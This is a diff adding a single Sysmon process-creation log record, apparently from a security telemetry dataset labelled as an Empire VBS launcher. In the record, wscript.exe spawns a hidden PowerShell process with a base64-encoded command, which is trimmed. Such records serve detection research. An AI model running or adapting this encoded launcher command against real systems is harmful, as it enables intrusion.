@@ -1,0 +1,10 @@
+{
+  "@timestamp": "2020-09-04T20:09:57.060Z",
+  "EventID": 1,
+  "Channel": "Microsoft-Windows-Sysmon/Operational",
+  "Hostname": "WORKSTATION5.theshire.local",
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "ParentImage": "C:\\Windows\\System32\\wscript.exe",
+  "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAFIAUwBpAE8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAUwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBFACAAMwApAHsAJAA2ADg...(trimmed)",
+  "dataset": "empire_launcher_vbs"
+}
